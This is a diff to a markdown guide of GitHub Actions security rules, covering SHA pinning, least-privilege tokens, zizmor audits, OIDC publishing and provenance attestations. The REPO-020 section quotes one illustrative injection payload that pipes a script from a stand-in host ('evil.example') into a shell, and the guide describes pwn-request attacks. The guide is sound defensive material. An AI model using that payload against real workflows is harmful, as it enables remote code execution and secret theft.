@@ -10,9 +10,17 @@
 - REPO-016 — Pin `runs-on` to a versioned runner image, not `-latest`
 - REPO-017 — Cancel superseded CI runs with `concurrency` and `cancel-in-progress`
 - REPO-018 — Set `timeout-minutes` on every job
+- REPO-019 — Pin every third-party GitHub Action and reusable workflow to a full 40-char commit SHA
+- REPO-020 — Pass untrusted GitHub Actions expressions via `env:`, never inline in `run:`
+- REPO-021 — Never check out untrusted PR head code inside `pull_request_target` or `workflow_run`
+- REPO-022 — Use OIDC federation and protected GitHub Environments instead of long-lived secrets
+- REPO-023 — Protect the default branch with Repository Rulesets
+- REPO-026 — Set `persist-credentials: false` on `actions/checkout` unless a step pushes
+- REPO-027 — Attach immutable SLSA build provenance attestations to released artifacts
 <!-- /toc -->
 
-Detailed entries for `REPO-009..REPO-011`, `REPO-013` and `REPO-016..REPO-018`. Each follows the four-part
+Detailed entries for `REPO-009..REPO-011`, `REPO-013`, `REPO-016..REPO-023`,
+`REPO-026`, and `REPO-027`. Each follows the four-part
 **What / Why / How / When NOT to apply** shape.
 
 Citations point at the [zizmor docs](https://docs.zizmor.sh/)
@@ -22,63 +30,62 @@ and GitHub's [secure use reference](https://docs.github.com/en/actions/reference
 
 ## REPO-009 — Statically audit GitHub Actions workflows (zizmor) for injection, over-broad permissions, persisted credentials and unpinned actions
 
-**What.** zizmor runs as a pre-commit hook (and thus in CI via
-`just hooks`, REPO-007) against every workflow file (plus
-`.github/dependabot.yml`, `action.yml` and `.pre-commit-{config,hooks}.yaml`), flagging
-template-injection, over-broad `permissions:`, persisted credentials, and
-unpinned actions.
+**What.** Run `zizmor` as a pre-commit hook (and in CI, optionally
+uploading SARIF to GitHub Code Scanning) against every workflow file,
+`.github/dependabot.yml`, `action.yml`, and `.pre-commit-{config,hooks}.yaml`
+to catch template injection ([REPO-020](#repo-020)), over-broad
+`permissions:` ([REPO-010](#repo-010)), persisted credentials
+([REPO-026](#repo-026)), and unpinned actions ([REPO-019](#repo-019)).
 
-**Why.** These are exactly the classes of GitHub Actions vulnerabilities
-that show up in real supply-chain incidents (a workflow that interpolates
-untrusted `${{ }}` input into a shell step, a token with more scope than
-the job needs, a checkout step that leaves credentials persisted for a
-later malicious step to exfiltrate). Catching them statically, before
-merge, is cheaper than an incident review.
+**Why.** These are the exact vulnerability classes exploited in GitHub
+Actions supply-chain incidents: untrusted `${{ }}` values interpolated into
+shell commands, over-privileged tokens, and mutable action tags. Catching
+them statically before merge is far cheaper than incident response.
 Source: https://docs.zizmor.sh/
 
 > `zizmor` is a static analysis tool for your CI/CD.
 > It can find and fix security issues in common CI/CD setups,
 > including GitHub Actions, Dependabot, and pre-commit.
 
-**How.** In `.pre-commit-config.yaml` (REPO-001):
+**How.** In `.pre-commit-config.yaml` ([REPO-001](./hooks-and-bots.md#repo-001)):
 
 ```yaml
-  # Static analysis of the workflows themselves: template injection, over-broad permissions,
-  # credential persistence, unpinned actions.
+  # Static analysis of workflows, dependabot.yml, and pre-commit config.
   - repo: https://github.com/zizmorcore/zizmor-pre-commit
     rev: c92afdf2c6ca336aaa8f39e2bd8d48f62dbd8e1f  # frozen: v1.31.1
     hooks:
       - id: zizmor
 ```
 
-The findings it raises map to fixes like these in the workflow:
+To also publish findings to GitHub's Security tab in CI, emit SARIF:
 
-```yaml
-      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1 — full-SHA pin
-        with:
-          persist-credentials: false  # nothing here pushes; don't leave a token in .git/config
-      - run: uv run --frozen just smoke-example "$EXAMPLE"
-        env:
-          EXAMPLE: ${{ matrix.example }}  # via env, never interpolated into the script
+```bash
+zizmor --format=sarif .github/workflows > zizmor.sarif
 ```
 
-**When NOT to apply.** A repo with no `.github/workflows/` (no CI at all)
-has nothing for zizmor to audit; a repo whose workflows are all generated
-and reviewed by a platform team upstream may run this audit there instead
-of per-repo.
+Pair with `github/codeql-action/upload-sarif@<40-char-sha>` under a job
+granted `security-events: write`. See [REPO-019](#repo-019),
+[REPO-020](#repo-020), and [REPO-026](#repo-026) for the canonical fixes
+for the findings `zizmor` raises.
+
+**When NOT to apply.** A repo with no `.github/workflows/` (no GitHub
+Actions CI) has nothing for `zizmor` to audit; a repo whose workflows are
+all centrally generated and audited by a platform team upstream may run
+`zizmor` in the generator repo instead.
 
 ---
 
 ## REPO-010 — Workflows start from `permissions: {}` and each job requests only the `GITHUB_TOKEN` scopes it needs
 
-**What.** Workflow-level `permissions: {}` removes every default scope;
-each job then declares exactly what it needs (for example
-`contents: read`).
+**What.** Declare workflow-level `permissions: {}` to drop all default
+`GITHUB_TOKEN` scopes, then grant each job only the minimum scopes it
+requires (for example `contents: read`).
 
-**Why.** The token's default scopes can be broad, and every step,
-third-party actions included, can use the token. Starting from nothing
-means a compromised or buggy step can do only what that job was
-explicitly granted.
+**Why.** Repository defaults can grant broad read/write scopes to every job
+and every third-party action step inside it. Starting from an empty scope
+set ensures a compromised or buggy step cannot push commits, create
+releases, or alter PRs unless that specific job explicitly requested that
+permission.
 Source: https://docs.github.com/en/actions/reference/security/secure-use.md
 
 > It's good security practice to set the default permission for the `GITHUB_TOKEN` to read access only for repository contents. The permissions can then be increased, as required, for individual jobs within the workflow file.
@@ -93,25 +100,30 @@ on:
     branches: [main]
   pull_request:
 
-# Least privilege: nothing by default; each job asks for exactly what it needs.
+# Least privilege: nothing by default; each job asks for only what it needs.
 permissions: {}
+
+concurrency:
+  group: ${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
 
 jobs:
   check:
     runs-on: ubuntu-24.04
+    timeout-minutes: 15
     permissions:
       contents: read
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
         with:
           persist-credentials: false
-      - uses: astral-sh/setup-uv@c18668ad3cf93ea998bef934396af7bb5c839dc7  # v10.2.0
-      - run: uv sync --locked
-      - run: uv run --frozen just test
+      - run: just check
 ```
 
-**When NOT to apply.** Never skip it; a job that genuinely needs write
-access (a release, a PR comment) declares that one scope on that one job.
+**When NOT to apply.** Never omit `permissions: {}` on a GitHub Actions
+workflow; a job that legitimately needs write access (publishing a release,
+commenting on a PR, uploading SARIF) declares that single scope on that
+single job.
 
 ---
 
@@ -121,17 +133,16 @@ access (a release, a PR comment) declares that one scope on that one job.
 
 **What.** Generate a workflow dependency lockfile with the
 `gh actions-lock` CLI extension and commit it. It pins every action your
-workflows use, transitive actions included, to a commit SHA and records
+workflows use — transitive actions included — to a commit SHA and records
 the source repository's numeric identity. A CI job runs
-`gh actions-lock --verify` on every pull request, and CODEOWNERS
-(REPO-008) owns the lockfile. The feature is in public preview.
+`gh actions-lock --verify` on every pull request, and `CODEOWNERS`
+([REPO-008](./hooks-and-bots.md#repo-008)) owns the lockfile. The feature
+is in public preview.
 
-**Why.** A tag such as `@v3` resolves to whatever commit it points at
-when the job runs; if a maintainer account is compromised and the tag is
-repointed, your CI runs the new code. Full-SHA pins (REPO-009) fix that
-only for direct references and only where someone wrote them. The
-lockfile also covers actions your actions call, and the runner checks
-the locked commit and repository identity at job start.
+**Why.** Direct SHA pins ([REPO-019](#repo-019)) protect actions referenced
+directly in your workflow files, but an action can still call nested
+composite actions by mutable tag. The lockfile pins transitive actions as
+well and checks repository identity at job start.
 Source: https://docs.github.com/en/actions/concepts/security/workflow-dependency-lockfiles.md
 
 > A workflow dependency lockfile pins a commit SHA to every action (including transitive dependencies) and reusable workflow your workflows depend on.
@@ -145,10 +156,26 @@ git add .github/workflows/
 ```
 
 ```yaml
-# .github/workflows/verify-lockfile.yml: fails when actions.lock is stale or a pin no longer verifies
+# .github/workflows/verify-lockfile.yml: fails when actions.lock is stale or a pin fails verification
+name: Verify actions.lock
+
+on:
+  pull_request:
+    paths:
+      - ".github/workflows/**"
+  push:
+    branches: [main]
+
+permissions: {}
+
+concurrency:
+  group: ${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+
 jobs:
   verify:
     runs-on: ubuntu-24.04
+    timeout-minutes: 10
     permissions:
       contents: read
     env:
@@ -157,21 +184,24 @@ jobs:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
         with:
           persist-credentials: false
-      - run: gh extension install github/gh-actions-lock --pin v0.4.0
-      - run: gh actions-lock --verify
+      # Avoid mutable tags; pin to an immutable commit SHA (or download a SHA-256-verified
+      # release binary from github/gh-actions-lock releases when --pin requires a tag).
+      - run: |
+          gh extension install github/gh-actions-lock --pin <40-char-commit-sha>
+          gh actions-lock --verify
 ```
 
-Dependabot (REPO-002) regenerates the matching lockfile entry in its own
-action bumps. Never edit `actions.lock` by hand. For a commit-time check,
-`gh actions-lock --verify-local --no-fix` is offline but checks coverage
-only, not provenance. Once every workflow is onboarded, the **Require
-lockfile** policy blocks runs of targeted workflows that aren't.
+Dependabot ([REPO-002](./hooks-and-bots.md#repo-002)) regenerates matching
+lockfile entries on action bumps. Never edit `actions.lock` by hand. For a
+local offline coverage check, run `gh actions-lock --verify-local --no-fix`.
+Once every workflow is onboarded, the **Require lockfile** policy blocks
+runs of targeted workflows that lack a lockfile.
 
-**When NOT to apply.** GitHub Enterprise Server, which the extension
-doesn't support. While the feature is in preview, keep REPO-009's
-full-SHA pins as well. The lockfile doesn't lock reusable workflows
-called from another repository (that repository's own lockfile covers
-them) or container images.
+**When NOT to apply.** GitHub Enterprise Server, which the extension does
+not support. While the feature is in preview, keep [REPO-019](#repo-019)'s
+full-SHA pins as well. The lockfile does not lock reusable workflows called
+from another repository (that repository's own lockfile covers them) or
+container images.
 
 ---
 
@@ -179,15 +209,17 @@ them) or container images.
 
 **What.** Enable CodeQL **default setup** (Settings → Advanced Security →
 CodeQL analysis → Set up → Default). With no workflow file to maintain,
-it scans the default branch and protected branches on push, pull
-requests against them, and runs a weekly scan. It picks up new CodeQL
-languages, GitHub Actions workflows included, automatically.
+it scans the default branch and protected branches on push, pull requests
+against them, and on a weekly schedule, automatically picking up new
+CodeQL languages including GitHub Actions workflows.
 
-**Why.** Secret scanning (REPO-004, REPO-012) finds credentials, not
-vulnerable code; zizmor (REPO-009) audits only workflows. Without code
-scanning, an injection or path-traversal bug in the code itself has no
-gate before merge. Default setup is free for public repositories; private
-and internal ones need GitHub Code Security.
+**Why.** Secret scanning ([REPO-004](./hooks-and-bots.md#repo-004),
+[REPO-012](./hooks-and-bots.md#repo-012)) catches credentials, not
+vulnerable code; `zizmor` ([REPO-009](#repo-009)) audits only CI/CD config.
+Without code scanning, injection or path-traversal flaws in application
+code have no automated security gate before merge. Default setup is free
+for public repositories; private and internal ones need GitHub Code
+Security.
 Source: https://docs.github.com/en/code-security/how-tos/find-and-fix-code-vulnerabilities/configure-code-scanning/configure-code-scanning.md
 
 > We recommend that you start using code scanning with default setup.
@@ -200,88 +232,84 @@ gh api -X PATCH repos/OWNER/REPO/code-scanning/default-setup -f state=configured
 ```
 
 **When NOT to apply.** Repositories that need a custom build for a
-compiled language, a matrix or a different schedule use advanced setup (a
-CodeQL workflow) instead; switching to default setup disables that
-workflow. Repositories with no CodeQL-supported language gain nothing,
-though enabling it there costs no Actions minutes.
+compiled language, a custom query suite, or a custom schedule use advanced
+setup (a CodeQL workflow) instead; enabling default setup disables an
+existing CodeQL workflow. Repositories with no CodeQL-supported language
+gain nothing, though leaving it enabled costs no Actions minutes.
 
 ---
 
 ## REPO-016 — Pin `runs-on` to a versioned runner image, not `-latest`
 
-**What.** Write `runs-on: ubuntu-24.04` (or the `macos-`/`windows-`
-equivalent) instead of `ubuntu-latest`. Move the pin in a reviewed PR,
-before the image is deprecated.
+**What.** Write `runs-on: ubuntu-24.04` (or the versioned `macos-` /
+`windows-` equivalent) instead of `ubuntu-latest`. Upgrade the runner pin
+in a reviewed PR before the image nears deprecation.
 
-**Why.** `-latest` is a moving label. The runner-images README: "The
-`-latest` migration process is gradual and happens over 1-2 months" and
-"During this process, any workflow using the `-latest` label, may see
-changes in the OS version", so the same commit can pass on one run and
-fail on the next after a distro, glibc or preinstalled-tool bump, with no
-diff to blame. The same page says "To avoid unwanted migration, users can
-specify a specific OS version in the yaml file". On 2026-11-25,
-`ubuntu-latest` is Ubuntu 26.04 while many workflows were written for
-24.04.
+**Why.** `-latest` is a moving label whose rollout happens gradually over
+1–2 months. During a migration window, the same commit can run on two
+different OS releases with different glibc, OpenSSL, or preinstalled tools,
+causing nondeterministic CI breakage with no commit diff to blame. GitHub's
+runner-images docs explicitly advise pinning a specific OS version to avoid
+unwanted migrations.
 
 **How.**
 
 ```yaml
 jobs:
   check:
-    runs-on: ubuntu-24.04   # bump deliberately when the image nears deprecation
+    runs-on: ubuntu-24.04   # bump deliberately in a PR before image deprecation
 ```
 
-**When NOT to apply.** Jobs that exist to test against the newest OS
-(a canary job on `-latest` is fine), or a job that only runs a container
-image where the host OS does not matter. Pinned images are deprecated
-too ("we only support the latest 2 versions of an OS"), so schedule the
-bump.
+**When NOT to apply.** A dedicated canary job whose purpose is testing
+against the newest runner OS, or a job that executes exclusively inside a
+pinned container image where host userland does not affect the build.
+Pinned images are eventually deprecated (GitHub typically supports the
+latest two OS versions), so track deprecation notices.
 
 ---
 
 ## REPO-017 — Cancel superseded CI runs with `concurrency` and `cancel-in-progress`
 
-**What.** In a CI workflow triggered by `pull_request` or pushes to
-topic branches, add a workflow-level `concurrency` group keyed on the
-workflow and the ref, with `cancel-in-progress: true`.
+**What.** In CI workflows triggered by `pull_request` or topic-branch
+pushes, declare a workflow-level `concurrency` group keyed on workflow and
+ref, with `cancel-in-progress: true` for PR runs only.
 
-**Why.** Without it, every push to a PR starts a full run on a commit
-that is already stale. They all keep running and queue behind each
-other, so the run that matters waits and hosted minutes are spent on
-results no one reads. GitHub: "Use `concurrency` to ensure that only a
-single job or workflow using the same concurrency group will run at a
-time", and "To also cancel any currently running job or workflow in the
-same concurrency group, specify `cancel-in-progress: true`."
+**Why.** Without `concurrency`, rapid pushes to a PR leave stale runs
+consuming runners and queueing behind each other. Cancelling superseded PR
+runs returns feedback faster and cuts wasted runner minutes. Conversely,
+cancelling runs on the default branch or deploys leaves commits without
+check results or half-applied releases. Note that even with
+`cancel-in-progress: false`, GitHub keeps **at most one pending run** per
+concurrency group: if run #1 is in progress and run #2 is pending, pushing
+run #3 cancels pending run #2 and replaces it in the queue.
 
 **How.**
 
 ```yaml
 concurrency:
   group: ${{ github.workflow }}-${{ github.ref }}
-  # cancel only PR runs; main keeps every run
+  # Cancel superseded PR runs; queue (never cancel in-progress) on main/releases.
   cancel-in-progress: ${{ github.event_name == 'pull_request' }}
 ```
 
-**When NOT to apply.** Never cancel runs on the default branch (a
-cancelled run leaves a commit with no result), tag/release workflows,
-deploys or migrations (a cancel mid-deploy leaves a half-applied
-change); give those a group without `cancel-in-progress`, so they queue.
-Note a group keeps at most one pending run, so a third push replaces the
-pending second run (docs: "any existing `pending` job or workflow in the
-same concurrency group will be canceled").
+**When NOT to apply.** Never set `cancel-in-progress: true` on the default
+branch, tag/release workflows, deploys, or database migrations. On high-churn
+default branches where every single commit must be verified without
+skipping intermediate queued runs, omit `concurrency` on `push` to `main`
+(or key the group on `${{ github.run_id }}` for `main`) because a fixed
+group keeps at most one pending run.
 
 ---
 
 ## REPO-018 — Set `timeout-minutes` on every job
 
-**What.** Give each job an explicit `timeout-minutes`, about 2-3 times its
-normal duration, so a stuck job fails fast.
+**What.** Give every job an explicit `timeout-minutes`, roughly 2–3× its
+normal runtime, so a hung step fails fast instead of stalling for 6 hours.
 
-**Why.** The default is "360" ("The maximum number of minutes to let a
-job run before GitHub automatically cancels it. Default: 360"). A test
-that deadlocks or a download that never returns holds the runner, and any
-concurrency group slot (REPO-017), for up to 6 hours, burns billed
-minutes, and shows as "running" instead of failing.
+**Why.** GitHub Actions defaults `timeout-minutes` to `360` (6 hours). A
+deadlocked test, interactive prompt, or stalled network call holds both the
+runner and its concurrency group slot ([REPO-017](#repo-017)) for 6 hours,
+burning billed minutes while showing as "running".
 
 **How.**
 
@@ -292,7 +320,334 @@ jobs:
     timeout-minutes: 15
 ```
 
-**When NOT to apply.** Never omit it. Jobs that legitimately run for
-hours (large builds, long soak tests) get a ceiling above their normal
-runtime, not the default. A step-level `timeout-minutes` covers one
-unreliable step.
+**When NOT to apply.** Never omit `timeout-minutes` on CI jobs; long-running
+builds or soak tests should set a realistic ceiling above their normal
+duration rather than inheriting the 360-minute default. Add step-level
+`timeout-minutes` for an individual flaky or network-bound step.
+
+---
+
+## REPO-019 — Pin every third-party GitHub Action and reusable workflow to a full 40-char commit SHA
+
+**What.** Reference every third-party GitHub Action and cross-repo reusable
+workflow (`uses: owner/repo@<40-char-sha> # vX.Y.Z`) by its full 40-character
+commit SHA, paired with an inline `# vX.Y.Z` comment so humans and
+dependency bots ([REPO-002](./hooks-and-bots.md#repo-002)) can read and
+update the pin.
+
+**Why.** Git tags and branches are mutable pointers. In the March 2025
+`tj-actions/changed-files` compromise and the March 2026 `aquasecurity/trivy-action`
+supply-chain attack (`CVE-2026-33634`), attackers repointed existing version
+tags (`@v1`, `@v0.28.0`, etc.) to malicious commits that dumped CI secrets
+and runner memory across tens of thousands of repositories. A full 40-char
+commit SHA is content-addressed and cannot be silently moved. This is the
+canonical supply-chain rule referenced by
+[SEC-021](../../containers-best-practices/references/security-build.md#sec-021)
+and [UVP-030](../../uv-best-practices/references/ci.md#uvp-030).
+
+**How.**
+
+```yaml
+steps:
+  - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
+    with:
+      persist-credentials: false
+
+  - uses: astral-sh/setup-uv@c18668ad3cf93ea998bef934396af7bb5c839dc7  # v10.2.0
+```
+
+Same rule for reusable workflows from another repository:
+
+```yaml
+jobs:
+  release:
+    uses: myorg/shared-workflows/.github/workflows/release.yml@0123456789abcdef0123456789abcdef01234567  # v2.4.0
+```
+
+Enforce automatically with `zizmor` ([REPO-009](#repo-009)) and pair with
+`actions.lock` ([REPO-011](#repo-011)) to cover transitive composite
+actions.
+
+**When NOT to apply.** Local actions and reusable workflows within the
+*same* repository (`uses: ./.github/actions/...` or
+`uses: ./.github/workflows/...`) are already pinned to the checked-out
+commit and do not take a SHA.
+
+---
+
+## REPO-020 — Pass untrusted GitHub Actions expressions via `env:`, never inline in `run:`
+
+**What.** Never interpolate `${{ github.event.* }}`, `${{ inputs.* }}`,
+`${{ matrix.* }}`, `${{ steps.*.outputs.* }}`, or `${{ github.head_ref }}`
+directly inside a `run:` shell block. Bind the expression to a step `env:`
+variable and reference it as a double-quoted shell variable (`"$VAR"`).
+
+**Why.** GitHub Actions substitutes `${{ ... }}` **before** the shell
+parses the script. An attacker who opens a PR or issue with a crafted title,
+branch name, commit message, or body like `"; curl https://evil.example | sh #`
+achieves arbitrary command execution inside the runner with access to
+`GITHUB_TOKEN` and secrets. Passing through `env:` keeps the value data,
+not shell syntax.
+
+**How.**
+
+```yaml
+# Bad: attacker-controlled PR title is interpolated directly into bash syntax.
+# - run: echo "PR: ${{ github.event.pull_request.title }}"
+
+# Good: value enters the process environment; shell treats "$PR_TITLE" as inert data.
+- name: Log PR title
+  env:
+    PR_TITLE: ${{ github.event.pull_request.title }}
+    EXAMPLE: ${{ matrix.example }}
+  run: |
+    printf 'PR: %s\n' "$PR_TITLE"
+    just smoke-example "$EXAMPLE"
+```
+
+Enforce with `zizmor` ([REPO-009](#repo-009)), which flags `template-injection`
+on every inline expression in `run:`.
+
+**When NOT to apply.** Never interpolate untrusted or semi-trusted
+expressions into `run:`; even `matrix.*` or `inputs.*` values should go
+through `env:` so quoting and whitespace bugs cannot creep in when inputs
+evolve.
+
+---
+
+## REPO-021 — Never check out untrusted PR head code inside `pull_request_target` or `workflow_run`
+
+**What.** Do not check out (`ref: ${{ github.event.pull_request.head.sha }}`)
+or execute code, scripts, build tools, or workflows from a fork/untrusted
+pull request inside a `pull_request_target` or `workflow_run` workflow.
+
+**Why.** Unlike `pull_request` (which runs fork PRs with a read-only token
+and no repository secrets), `pull_request_target` and `workflow_run` run in
+the context of the **base** repository with write-capable `GITHUB_TOKEN`
+and access to repository secrets. Checking out and executing the PR head
+(including `npm install`, `pytest`, `pre-commit`, `Makefile`, or a custom
+action) gives any fork contributor immediate remote code execution with
+full secret exfiltration — the classic "pwn request" vulnerability.
+Source: https://docs.github.com/en/actions/reference/security/secure-use.md
+
+**How.** Split untrusted execution from privileged actions across two
+workflows:
+
+1. Run build/test/lint on `pull_request` (unprivileged, no secrets) and
+   upload a plain data artifact (e.g. a JSON report or coverage summary).
+2. If a privileged workflow (`workflow_run`) must post a PR comment or
+   label, download only that data artifact, validate/parse it as inert data
+   (never execute scripts from it, never check out the PR head), and keep
+   permissions minimal (`pull-requests: write` only):
+
+```yaml
+on:
+  workflow_run:
+    workflows: ["CI"]
+    types: [completed]
+
+permissions: {}
+
+jobs:
+  comment:
+    if: github.event.workflow_run.event == 'pull_request'
+    runs-on: ubuntu-24.04
+    timeout-minutes: 10
+    permissions:
+      pull-requests: write
+    steps:
+      - uses: actions/download-artifact@<40-char-sha>  # vX.Y.Z
+        with:
+          github-token: ${{ github.token }}
+          run-id: ${{ github.event.workflow_run.id }}
+          name: pr-summary
+      # Read only parsed JSON fields via env/stdin — never execute PR code or checkout PR head.
+```
+
+**When NOT to apply.** Never check out and execute untrusted fork PR code
+under `pull_request_target` or `workflow_run`. If a maintainer workflow
+genuinely needs to run privileged tests on an external PR, gate it behind a
+manual maintainer approval step or protected GitHub Environment
+([REPO-022](#repo-022)) after inspecting the exact commit SHA.
+
+---
+
+## REPO-022 — Use OIDC federation and protected GitHub Environments instead of long-lived secrets
+
+**What.** Authenticate cloud deploys and package/registry publishing (AWS,
+GCP, Azure, PyPI Trusted Publishers, npm, GHCR) using GitHub Actions OIDC
+short-lived tokens (`id-token: write`) scoped to a protected GitHub
+Environment (`environment: production` / `release`), and separate unprivileged
+build/test jobs from publish/deploy jobs.
+
+**Why.** Long-lived static credentials stored as repo-level secrets can be
+exfiltrated by any compromised workflow step, never expire on their own,
+and require manual rotation. OIDC tokens are minted per job, expire in
+minutes, and carry signed claims (`repository`, `ref`, `environment`) that
+the receiving cloud or registry verifies. Scoping deployment credentials
+to a protected Environment adds branch/tag restrictions and optional
+required reviewers, preventing untrusted PR jobs from touching production.
+
+**How.**
+
+```yaml
+permissions: {}
+
+jobs:
+  build:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
+        with:
+          persist-credentials: false
+      - run: just build
+      - uses: actions/upload-artifact@<40-char-sha>  # vX.Y.Z
+        with:
+          name: dist
+          path: dist/
+
+  publish:
+    needs: build
+    runs-on: ubuntu-24.04
+    timeout-minutes: 10
+    environment: release   # restricted to release tags / required reviewers in repo settings
+    permissions:
+      id-token: write      # OIDC Trusted Publishing — no static API token secret needed
+    steps:
+      - uses: actions/download-artifact@<40-char-sha>  # vX.Y.Z
+        with:
+          name: dist
+          path: dist/
+      - uses: pypa/gh-action-pypi-publish@<40-char-sha>  # vX.Y.Z
+```
+
+**When NOT to apply.** Target registries or internal platforms that do not
+support OIDC federation yet; in that case, still isolate the publish job,
+bind the static secret to a protected GitHub Environment (not a repo-wide
+secret), and set a short expiration with a rotation schedule.
+
+---
+
+## REPO-023 — Protect the default branch with Repository Rulesets
+
+**What.** Protect the default branch (and release branches/tags) with
+GitHub **Repository Rulesets** enforcing pull requests before merge,
+required status checks, code-owner approval ([REPO-008](./hooks-and-bots.md#repo-008)),
+and blocking force-pushes and branch deletion.
+
+**Why.** `CODEOWNERS`, `zizmor`, secret scanning, and CI tests are only
+advisory if anyone with write access can push directly to `main` or
+force-push over history. Repository Rulesets supersede legacy branch
+protection rules, support layering across branches and tags (e.g., protecting
+`v*` release tags from deletion/repointing), and have explicit bypass audit
+trails.
+
+**How.** Settings → Rules → Rulesets → New branch ruleset (targeting
+`~DEFAULT_BRANCH`), enabling:
+
+- Restrict deletions
+- Block force pushes
+- Require a pull request before merging (with **Require review from Code Owners** enabled and **Dismiss stale pull request approvals when new commits are pushed**)
+- Require status checks to pass (listing your required CI jobs, e.g. `check`)
+
+Verify or inspect via `gh`:
+
+```bash
+gh api repos/OWNER/REPO/rulesets --jq '.[] | {name, enforcement, target}'
+```
+
+Create a matching tag ruleset targeting `refs/tags/v*` with **Restrict
+deletions** and **Restrict updates** so published release tags cannot be
+repointed.
+
+**When NOT to apply.** Repositories not hosted on GitHub (use the
+equivalent protected-branch rules in GitLab/Bitbucket/Forgejo). Solo
+repositories without a second reviewer can require PRs + required status
+checks + no force-push while setting required approving reviews to `0`.
+
+---
+
+## REPO-026 — Set `persist-credentials: false` on `actions/checkout` unless a step pushes
+
+**What.** Pass `persist-credentials: false` on every `actions/checkout`
+step unless a subsequent step in the same job explicitly pushes commits or
+tags back to the repository.
+
+**Why.** By default, `actions/checkout` writes the job's `GITHUB_TOKEN` (or
+custom PAT) into `.git/config` as an `extraheader` that remains readable on
+disk for every later step, test runner, or compromised dependency build
+script in the job. Setting `persist-credentials: false` strips that
+credential immediately after checkout so arbitrary code executed during
+build/test cannot trivially authenticate git pushes with it.
+
+**How.**
+
+```yaml
+steps:
+  - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
+    with:
+      persist-credentials: false
+```
+
+Enforce across all workflows with `zizmor` ([REPO-009](#repo-009)), which
+flags missing `persist-credentials: false` under `artipacked`.
+
+**When NOT to apply.** A dedicated release or automation job that checks
+out the repo specifically to `git push` commits or tags; isolate that push
+into its own minimal job with `contents: write` rather than leaving
+credentials persisted during untrusted build/test steps.
+
+---
+
+## REPO-027 — Attach immutable SLSA build provenance attestations to released artifacts
+
+**What.** Generate and attach signed SLSA build provenance attestations to
+released binaries, packages, or container images using
+`actions/attest-build-provenance` with `attestations: write` and
+`id-token: write`.
+
+**Why.** A checksum file uploaded alongside a release only proves the
+artifact was not corrupted in transit; it does not prove *which* commit and
+workflow built it. Signed Sigstore/SLSA provenance ties the artifact's
+SHA-256 digest cryptographically to the exact source repository, commit SHA,
+and GitHub Actions workflow ref, letting downstream consumers verify origin
+with `gh attestation verify`.
+
+**How.**
+
+```yaml
+jobs:
+  release:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    permissions:
+      contents: write        # upload release assets
+      id-token: write        # Sigstore OIDC signing
+      attestations: write    # store provenance attestation on GitHub
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
+        with:
+          persist-credentials: false
+      - run: just build-release
+      - name: Attest build provenance
+        uses: actions/attest-build-provenance@<40-char-sha>  # vX.Y.Z
+        with:
+          subject-path: "dist/*"
+```
+
+Consumers verify downloaded artifacts with:
+
+```bash
+gh attestation verify dist/mytool-linux-amd64.tar.gz --owner OWNER
+```
+
+For container images built with Buildx, also see `BUILDX-013` in
+[`containers-best-practices`](../../containers-best-practices/references/buildx.md#buildx-013)
+(registry compatibility caveats for OCI attestations).
+
+**When NOT to apply.** Internal-only CI runs that never publish release
+artifacts, or private repositories on plans without GitHub Artifact
+Attestations enabled.
